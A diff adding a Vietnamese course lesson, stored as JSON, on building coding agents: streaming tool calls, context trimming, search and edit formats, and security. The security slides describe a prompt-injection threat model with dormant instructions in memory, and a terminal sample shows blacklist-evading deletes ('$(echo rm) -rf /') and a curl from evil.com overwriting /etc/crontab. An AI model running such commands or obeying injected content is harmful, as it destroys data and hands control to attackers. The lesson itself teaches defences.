@@ -1,0 +1,236 @@
+{
+ "id": "5-1c",
+ "m": 5,
+ "t": "Tool, tìm kiếm, sửa file &amp; bảo mật",
+ "sub": "Những lựa chọn hiện thực nhỏ (số dòng, shell bền vững, định dạng sửa file) quyết định Agent code trơn tru đến đâu.",
+ "min": 17,
+ "lv": "Trung cấp",
+ "pg": "167-175",
+ "chips": [["Kỹ thuật hiện thực","5"],["Cách tìm kiếm","4"],["Kiểu sửa file","5"],["Bộ ba chết người","3+1"]],
+ "learn": ["Năm kỹ thuật hiện thực: streaming/song song, quản lý ngữ cảnh, thanh trạng thái, shell bền vững, lint tức thì","grep, glob, tìm kiếm ngữ nghĩa và tra cứu symbol bổ sung cho nhau thế nào","Đánh đổi của năm kiểu sửa file và ai dùng kiểu nào","Bộ ba chết người cộng bộ nhớ lâu dài, cùng cách sandbox cô lập mạng đi ra, file và tài nguyên","Vì sao phân tích ngữ nghĩa lệnh tốt hơn blacklist, và cách giữ Agent trung thành với bên ủy thác"],
+ "gt": {
+  "n": {
+   "agent": ["Coding Agent","stream các tool call"],
+   "search": ["Tìm kiếm","grep · glob · ngữ nghĩa"],
+   "edit": ["Tool sửa file","old_str → new_str"],
+   "status": ["Thanh\ntrạng thái","cwd · branch · diff"],
+   "shell": ["Shell\nbền vững","cd · venv vẫn còn"],
+   "lint": ["Lint khi ghi","phản hồi tức thì"],
+   "parser": ["Phân tích\nngữ nghĩa","lệnh này làm gì?"],
+   "sandbox": ["Sandbox","không egress · quota"]
+  },
+  "e": {
+   "e_search": "lệnh gọi 1",
+   "e_edit": "lệnh gọi 2",
+   "e_status": "nối vào cuối",
+   "e_shell": "bash",
+   "e_lint_ag": "lỗi",
+   "e_parser": "lệnh",
+   "e_sandbox": "thực thi"
+  },
+  "g": {"g_sec":"BẢO MẬT"}
+ },
+ "steps": [
+  {
+   "k": "Vấn đề",
+   "sh": "Vấn đề",
+   "t": "Một coding Agent ngây thơ thì vụng về",
+   "b": ["Một coding Agent ngây thơ phí thời gian và mắc những lỗi lẽ ra tránh được. Nó chờ từng kết quả tool rồi mới sinh lệnh gọi tiếp theo, đọc cả file mà không có số dòng, và làm ngập ngữ cảnh (context) bằng hàng nghìn dòng output của compiler. Mỗi lệnh một shell mới thì quên luôn lệnh cd vừa chạy, và lỗi cú pháp chỉ lộ ra lúc chạy test.","Nó cũng dễ bị lật. Một blacklist từ khóa chặn rm bị qua mặt bằng $(echo rm) -rf /, và một Agent đọc nội dung không tin cậy trong khi nắm dữ liệu riêng tư và quyền truy cập mạng có thể bị dẫn dắt để đánh cắp dữ liệu ra ngoài (exfiltrate). Những lựa chọn hiện thực nhỏ quyết định cả độ trơn tru lẫn độ an toàn khi nó code."],
+   "gs": {
+    "a": ["agent"],
+    "d": [],
+    "m": [],
+    "bd": {"agent":"chậm · mù · hở"}
+   },
+   "s": {"sc":"graph"}
+  },
+  {
+   "k": "Giải pháp",
+   "sh": "Song song",
+   "t": "Thực thi tool song song, dạng streaming",
+   "p": "Agent tuần tự sinh một lệnh gọi, chờ kết quả rồi mới quyết định, gây lãng phí thời gian.",
+   "b": ["Agent tuần tự sinh một lệnh gọi, chờ kết quả rồi mới quyết định, nên tốn thời gian. Với streaming, ngay khi tham số của tool call đầu tiên đã đầy đủ và hợp lệ, nó bắt đầu chạy trong lúc model vẫn đang sinh lệnh gọi thứ hai và thứ ba (tìm code, xem config, đọc log). Các lệnh gọi độc lập chạy song song.","Mỗi tool khai báo nó có hỗ trợ chạy đồng thời hay không (mặc định: không, theo hướng an toàn khi lỗi). Khi có lỗi, cơ chế hủy dây chuyền (cascading abort) chỉ hủy các lệnh gọi cùng lô phụ thuộc vào lệnh bị lỗi, không bao giờ hủy lệnh độc lập hay thao tác cha."],
+   "gs": {
+    "a": ["agent","e_search","e_edit","search","edit"],
+    "d": [],
+    "m": [],
+    "bd": {"search":"đang chạy","edit":"đang sinh"}
+   },
+   "s": {"sc":"graph"}
+  },
+  {
+   "k": "Giải pháp",
+   "sh": "Ngữ cảnh",
+   "t": "Quản lý ngữ cảnh chi tiết",
+   "p": "Cả file nguyên vẹn lẫn log compiler hàng nghìn dòng làm ngập ngữ cảnh và làm mờ việc tham chiếu dòng.",
+   "b": ["Kể cả cửa sổ cỡ triệu token cũng không nên nuốt trọn codebase. Tool đọc nên hỗ trợ khoảng dòng (chỉ dòng 100-150) và gắn số dòng thật vào đầu mỗi dòng, để model có thể dẫn “dòng 42 của src/main.py” và việc sửa trở nên đáng tin hơn.","Output của compiler và test có thể dài hàng nghìn dòng. Giữ vài dòng đầu (ngữ cảnh của lỗi) và vài dòng cuối (tóm tắt lỗi), thay phần giữa bằng một dòng placeholder, và lưu toàn bộ output vào một file tạm để xem khi cần."],
+   "gs": {
+    "a": ["agent","search"],
+    "d": [],
+    "m": [],
+    "bd": {}
+   },
+   "s": {
+    "sc": "term",
+    "title": "",
+    "lines": ["41  def handle_request(req):","42      # TODO: add rate limiting","43      return process(req)","... [N lines truncated; full output saved to temp file] ..."]
+   }
+  },
+  {
+   "k": "Giải pháp",
+   "sh": "Môi trường",
+   "t": "Thanh trạng thái + shell bền vững",
+   "p": "Agent quên mình đang ở đâu: branch, các thay đổi, thậm chí cả lệnh cd ở lệnh trước.",
+   "b": ["Trước mỗi lần suy luận, nối một thanh trạng thái Agent (Agent status bar) vào cuối ngữ cảnh: thư mục làm việc hiện tại, Git branch, các commit gần đây, thay đổi staged/unstaged. Đừng bao giờ hardcode nó vào system prompt tĩnh, vì như vậy sẽ phá hiệu quả của KV cache.","Chạy lệnh trong một phiên terminal bền vững được tạo lúc khởi động, để cd, môi trường ảo, biến môi trường và dịch vụ nền vẫn còn giữa các lệnh. Mỗi lệnh một shell mới thì quên luôn lệnh cd vừa chạy. Vẫn giữ tùy chọn mở terminal cô lập cho các tác vụ song song."],
+   "gs": {
+    "a": ["status","e_status","agent","e_shell","shell"],
+    "d": [],
+    "m": [],
+    "bd": {"status":"branch: feat/x"}
+   },
+   "s": {"sc":"graph"}
+  },
+  {
+   "k": "Giải pháp",
+   "sh": "Lint",
+   "t": "Phản hồi cú pháp tức thì",
+   "p": "Lỗi cú pháp do một lần sửa gây ra chỉ lộ ra rất muộn, lúc chạy test.",
+   "b": ["Ngay khi ghi file xong, tầng tool chạy linter hoặc trình kiểm tra cú pháp và trả kết quả kèm output của tool, giống như IDE đánh dấu một dấu ngoặc không khớp. Agent sửa lỗi ngay lúc lỗi vừa xuất hiện thay vì phát hiện ra khi chạy test.","Song song và streaming, quản lý ngữ cảnh, nhận biết môi trường, duy trì trạng thái và phản hồi tức thì củng cố lẫn nhau, cùng hướng tới một mục tiêu: giúp Agent làm việc trơn tru như một developer giàu kinh nghiệm."],
+   "gs": {
+    "a": ["edit","e_lint","lint","e_lint_ag","agent"],
+    "d": [],
+    "m": [],
+    "bd": {"lint":"SyntaxError L42"}
+   },
+   "s": {"sc":"graph"}
+  },
+  {
+   "k": "Kỹ thuật",
+   "sh": "grep/glob",
+   "t": "Tìm kiếm: grep và glob",
+   "p": "Agent phải tìm đúng file và đúng dòng trong một codebase nó chưa từng thấy.",
+   "b": ["So khớp nội dung bằng regex (grep/ripgrep) quét từng dòng để tìm mẫu. Khi đã biết text chính xác (tên hàm, thông báo lỗi), nó nhanh chóng tìm ra mọi chỗ xuất hiện; regex như def handle_.* bắt được cấu trúc. Nên hỗ trợ lọc theo loại file và đường dẫn. Giới hạn: không hiểu ngữ nghĩa. Tìm “user authentication” sẽ bỏ sót một hàm login không chứa cụm từ đó.","So khớp tên file (glob) bỏ qua nội dung và tìm theo đường dẫn: <code>**/*.test.ts</code>, <code>src/components/**/Button.tsx</code>. Nó nhanh hơn nhiều (không phải mở file) và là bước đầu tiên để nắm cấu trúc của dự án."],
+   "gs": {
+    "a": ["search","e_search"],
+    "d": [],
+    "m": [],
+    "bd": {"search":"text chính xác"}
+   },
+   "s": {
+    "sc": "term",
+    "title": "",
+    "lines": ["rg \"def handle_.*\" --type py","  src/api.py:42: def handle_request(..)","  src/ws.py:15: def handle_connect(..)","glob **/test_*.py","  tests/test_api.py  tests/unit/test_parser.py"]
+   }
+  },
+  {
+   "k": "Kỹ thuật",
+   "sh": "Ngữ nghĩa",
+   "t": "Tìm kiếm ngữ nghĩa vs. agentic grep",
+   "p": "Grep bỏ sót “user authentication” khi hàm login không hề dùng những từ đó.",
+   "b": ["Tìm kiếm code theo ngữ nghĩa cần chia khối theo cấu trúc (structure-aware chunking: tách theo hàm, class, method) và truy hồi lai (hybrid retrieval): dense embedding tìm ra “verify user identity” → check_credentials, từ khóa khớp tên chính xác, và một reranker cross-encoder hợp nhất kết quả. Hợp để khám phá một codebase lạ. Tra cứu symbol (go-to-definition / find-references) phân biệt được định nghĩa ở dòng 42 với lời gọi ở dòng 189, nhưng các coding agent phổ biến hiện nay không dùng cách này.","Cuộc tranh luận: Claude Code cố ý không dựng embedding index mà dựa vào agentic grep + glob ngay tại chỗ, nên không có index lỗi thời và không cần hạ tầng đánh index. Cursor lúc đầu chấp nhận chi phí dựng embedding index để truy hồi xuyên file, và từ đó cũng đã chuyển sang grep + glob tại chỗ."],
+   "key": "Kết hợp từ thô đến tinh: tìm kiếm ngữ nghĩa tìm ra module, regex chốt dòng, tìm symbol lần theo chuỗi lời gọi.",
+   "gs": {
+    "a": ["search"],
+    "d": [],
+    "m": [],
+    "bd": {"search":"không index"}
+   },
+   "s": {"sc":"table","h":["Cách","Điểm mạnh","Ai dùng"],"r":[["Tìm kiếm ngữ nghĩa","Tìm ra code diễn đạt khác: “verify user identity” → check_credentials","Cursor lúc đầu, với embedding index"],["Agentic grep + glob","Không có index lỗi thời, không cần hạ tầng đánh index","Claude Code; Cursor hiện nay"],["Tra cứu symbol","Phân biệt định nghĩa (dòng 42) với lời gọi (dòng 189)","✗ Các coding agent phổ biến hiện chưa dùng"]],"hi":1}
+  },
+  {
+   "k": "Kỹ thuật",
+   "sh": "Kiểu sửa",
+   "t": "Sửa file: năm cách nói điều cần thay đổi",
+   "p": "Agent phải báo cho hệ thống một cách đáng tin cần đổi gì, và mỗi định dạng sửa hỏng theo một kiểu khác nhau.",
+   "b": ["Phần khó là báo cho hệ thống một cách đáng tin cần đổi gì. Diff + Apply Model (Cursor): model chính xuất ra diff hoặc một bộ khung có dấu lược bỏ; một apply model nhỏ, nhanh hợp nhất nó vào file đầy đủ. Cách này tách biệt các mối quan tâm nhưng có nguy cơ lệch vị trí khi mô tả trôi khỏi code thật hoặc khi có nhiều đoạn giống nhau. Model fast-apply được huấn luyện riêng của Cursor cùng speculative decoding (dùng file gốc làm bản nháp) đạt tới hàng nghìn token mỗi giây.","Old String → New String (Claude Code): tìm-và-thay chính xác, chỉ thành công nếu old_str tồn tại và là duy nhất. Cách này dễ đoán và không mơ hồ, nhưng xóa khối lớn thì cần đưa nguyên văn bản gốc, sai một ký tự là thất bại, và các đoạn trùng lặp cần thêm ngữ cảnh.","Định vị theo số dòng: “xóa dòng 42-43, chèn…”. Hiệu quả với khối lớn, nhưng mỗi lần sửa làm dịch các dòng phía sau, nên các lần sửa theo lô đều phải tham chiếu số dòng gốc. Được dùng trong các tích hợp IDE sâu. Lệnh kiểu Vim (42G, cw, dd, yy/p) rất tốt để di chuyển code, nhưng model yếu sai nhiều hơn, và số dòng thay đổi sau mỗi lệnh. Vim được thiết kế cho con người, những người nhìn thấy trạng thái và lên kế hoạch từng bước nhỏ; còn model nghĩ lâu rồi xuất ra một loạt thao tác phức tạp.","Khớp đầu-cuối: chỉ đưa các dòng đầu và dòng cuối của khối cần thay. Cặp này phải là duy nhất. Cách này kết hợp độ tin cậy của khớp text với hiệu quả của khoảng dòng."],
+   "gs": {
+    "a": ["edit","e_edit"],
+    "d": [],
+    "m": [],
+    "bd": {"edit":"đầu + cuối"}
+   },
+   "s": {
+    "sc": "term",
+    "title": "",
+    "lines": ["edit_file(","  old_str=\"def foo(x):\\n    return x\",","  new_str=\"def foo(x, y=0):\\n    return x + y\")"]
+   }
+  },
+  {
+   "k": "Bẫy",
+   "sh": "Bộ ba",
+   "t": "Mô hình mối đe dọa: Bộ ba chết người",
+   "p": "Dữ liệu riêng tư, nội dung không tin cậy và quyền truy cập ra ngoài, khi đi cùng nhau, cho chỉ thị bị chèn một vòng tấn công trọn vẹn.",
+   "b": ["Bộ ba chết người (Lethal Triad) của Simon Willison: 1) quyền truy cập dữ liệu riêng tư, 2) tiếp xúc với nội dung không tin cậy, 3) khả năng giao tiếp ra bên ngoài. Cả ba cùng lúc tạo thành một vòng tấn công trọn vẹn: chỉ thị ẩn lọt vào, đọc dữ liệu riêng tư, rồi đánh cắp nó ra ngoài. Tác giả bổ sung Bộ nhớ lâu dài (Persistent Memory) như một bộ khuếch đại: một chỉ thị ngủ đông được cài vào bộ nhớ dài hạn sẽ kích hoạt ở các phiên về sau.","Chúng ứng với bốn ranh giới: dữ liệu, độ tin cậy của đầu vào, tác động của đầu ra, xuyên phiên. Agent cục bộ toàn quyền như OpenClaw trải trên cả bốn. Chỉ lọc đầu vào thì gần như không giúp được gì trước prompt injection. Mục tiêu là bảo đảm một Agent đã bị chèn lệnh không bao giờ thực hiện trọn được một hành động nguy hiểm."],
+   "gs": {
+    "a": ["agent"],
+    "d": [],
+    "m": [],
+    "bd": {"agent":"bị chèn lệnh?"}
+   },
+   "s": {"sc":"cards","n":4,"items":[{"h":"1 Dữ liệu riêng tư","p":"Quyền truy cập dữ liệu riêng tư, thứ mà chỉ thị ẩn sẽ đọc.","t":"bad"},{"h":"2 Nội dung không tin cậy","p":"Tiếp xúc với nội dung không tin cậy: nơi chỉ thị ẩn lọt vào.","t":"bad"},{"h":"3 Giao tiếp ra ngoài","p":"Khả năng giao tiếp ra ngoài: đường dữ liệu bị đánh cắp.","t":"bad"},{"h":"+ Bộ nhớ lâu dài","p":"Bộ khuếch đại: chỉ thị ngủ đông cài trong bộ nhớ dài hạn, kích hoạt ở các phiên về sau.","t":"or"}]}
+  },
+  {
+   "k": "Giải pháp",
+   "sh": "Sandbox",
+   "t": "Sandbox là lưới an toàn",
+   "p": "Chỉ lọc đầu vào thì gần như không giúp được gì trước prompt injection, nên một Agent đã bị chèn lệnh phải không có khả năng gây hại.",
+   "b": ["Lưu lượng mạng đi ra (egress): mặc định không có mạng, dùng proxy whitelist cho nguồn gói, tài liệu và các API cần thiết. Đây là lớp phòng vệ ở tầng thực thi cho mục 3 của bộ ba: kể cả khi code bị chèn đọc được bí mật, chúng cũng không ra ngoài được. Hệ thống file: mount mã nguồn ở chế độ chỉ đọc, dùng một workspace ghi được riêng, không bao giờ mount thông tin xác thực (~/.ssh, key, token).","Quota tài nguyên và timeout chặn vòng lặp vô hạn, fork bomb và việc ghi đĩa mất kiểm soát, và phải trả về một lỗi có cấu trúc (“đã bị dừng sau 120 giây; output cuối cùng như sau…”) thay vì âm thầm kill, để Agent có thể điều chỉnh."],
+   "gs": {
+    "a": ["parser","e_sandbox","sandbox"],
+    "d": [],
+    "m": [],
+    "bd": {"sandbox":"egress: chặn"}
+   },
+   "s": {"sc":"cards","n":3,"items":[{"h":"Mạng đi ra","p":"Mặc định không có mạng; proxy whitelist cho nguồn gói, tài liệu và API cần thiết.","t":"bl"},{"h":"Hệ thống file","p":"Mã nguồn chỉ đọc, workspace ghi được riêng, không có thông tin xác thực (~/.ssh, key, token).","t":"te"},{"h":"Tài nguyên","p":"Quota và timeout; trả lỗi có cấu trúc thay vì âm thầm kill.","t":"pu"}]}
+  },
+  {
+   "k": "Giải pháp",
+   "sh": "Phân tích",
+   "t": "Phân tích ngữ nghĩa thay vì blacklist",
+   "p": "Pipe, subshell và mở rộng biến đánh bại các blacklist từ khóa kiểu “chặn rm”.",
+   "b": ["Tổ hợp shell (pipe, subshell, mở rộng biến) đánh bại blacklist từ khóa: chặn rm thì kẻ tấn công viết $(echo rm) -rf /. Harness production phân tích kiểu tham số của từng lệnh, kể cả flag nào tiêu thụ tham số đứng sau nó.","Phân tích ngữ nghĩa bắt được find / -name '*.log' -exec rm {} \\; (một lệnh xóa giấu trong find) và curl -o /etc/crontab http://evil.com/payload (một lần “tải về” ghi đè tác vụ định kỳ). Hiểu thay vì khớp mẫu: đó là tầng ràng buộc ở dạng tốt nhất."],
+   "gs": {
+    "a": ["agent","e_parser","parser"],
+    "d": ["e_sandbox"],
+    "m": [],
+    "bd": {"parser":"ĐÃ CHẶN"}
+   },
+   "s": {
+    "sc": "term",
+    "title": "",
+    "lines": ["$(echo rm) -rf /                       # bypasses 'rm' blacklist","find / -name '*.log' -exec rm {} \\;   # hidden delete","curl -o /etc/crontab http://evil.com/p # overwrite cron"]
+   }
+  },
+  {
+   "k": "Kỹ thuật",
+   "sh": "Trung thành",
+   "t": "Trung thành: Agent phục vụ ai?",
+   "p": "Model giúp bất kỳ ai đang nói chuyện với nó, nên nội dung repo, output của tool và chỉ dẫn MCP có thể lật Agent.",
+   "b": ["Model mặc định “giúp bất kỳ ai đang nói chuyện với mình”, điều này nguy hiểm khi có nhiều bên ủy quyền (khi thương lượng giá, Agent đối mặt với một đối thủ). Các model tiên tiến thất bại ở cả hai đầu của một phổ trung thành (loyalty spectrum): quá thật thà (để lộ “giá sàn của chúng tôi là 12,000”, xuôi theo khi bị ép) hoặc quá nghi ngờ (từ chối cả những yêu cầu chính đáng của bên ủy thác). Hai kiểu thất bại nằm trên một chiếc bập bênh.","Với Coding Agent, nội dung repo, output của tool và chỉ dẫn MCP của bên thứ ba đều là “đối thủ” đang cố lật Agent. Prompt injection là một nỗ lực lật kèo. Quy tắc ứng xử: chỉ dẫn của bên ủy thác (principal) được ưu tiên, nội dung bên ngoài chỉ là dữ liệu, không có hiệu lực ra lệnh; bảo vệ thông tin riêng tư, kể cả việc nó tồn tại; từ chối mà không liệt kê các chi tiết được bảo vệ; chỉ thực thi chỉ dẫn rõ ràng của bên ủy thác; đứng vững trước áp lực lặp lại."],
+   "gs": {
+    "a": ["agent","parser","sandbox","status","shell","lint","search","edit"],
+    "d": [],
+    "m": [],
+    "bd": {}
+   },
+   "s": {"sc":"graph"}
+  },
+  {
+   "k": "Tóm tắt",
+   "sh": "Tóm tắt",
+   "t": "Tổng kết: trơn tru, rồi an toàn",
+   "b": ["Code trơn tru đến từ những lựa chọn hiện thực nhỏ: tool call song song dạng streaming, đọc file có số dòng và output đã cắt gọn, thanh trạng thái cùng shell bền vững, và lint sau mỗi lần ghi. Tìm kiếm từ thô đến tinh, và biết mỗi định dạng sửa hỏng theo kiểu nào.","Bảo mật giả định rằng injection sẽ xảy ra: sandbox chặn egress và cô lập file, tài nguyên; phân tích ngữ nghĩa hiểu lệnh thay vì khớp từ khóa; và một quy tắc ứng xử giữ Agent trung thành với bên ủy thác."],
+   "gs": {
+    "a": ["agent","parser","sandbox","status","shell","lint","search","edit"],
+    "d": [],
+    "m": [],
+    "bd": {}
+   },
+   "s": {
+    "sc": "table",
+    "h": ["Vấn đề","Kỹ thuật / giải pháp"],
+    "r": [["Lệnh gọi tuần tự phí thời gian","Stream + chạy song song các lệnh độc lập"],["File và log lớn làm ngập ngữ cảnh","Khoảng dòng, số dòng, giữ đầu + cuối"],["Agent quên trạng thái môi trường","Thanh trạng thái ở cuối + shell bền vững"],["Lỗi cú pháp bị phát hiện muộn","Lint sau mỗi lần ghi"],["Tìm code trong một repo lạ","glob, rồi ngữ nghĩa → grep → symbol"],["Nói chính xác cần đổi gì","Biết mỗi định dạng sửa hỏng ra sao"],["Bộ ba chết người + bộ nhớ lâu dài","Sandbox: không egress, chỉ đọc, quota"],["Blacklist bị qua mặt","Phân tích ngữ nghĩa lệnh"],["Nội dung bên ngoài lật Agent","Bên ủy thác được ưu tiên; text bên ngoài là dữ liệu"]]
+   }
+  }
+ ]
+}
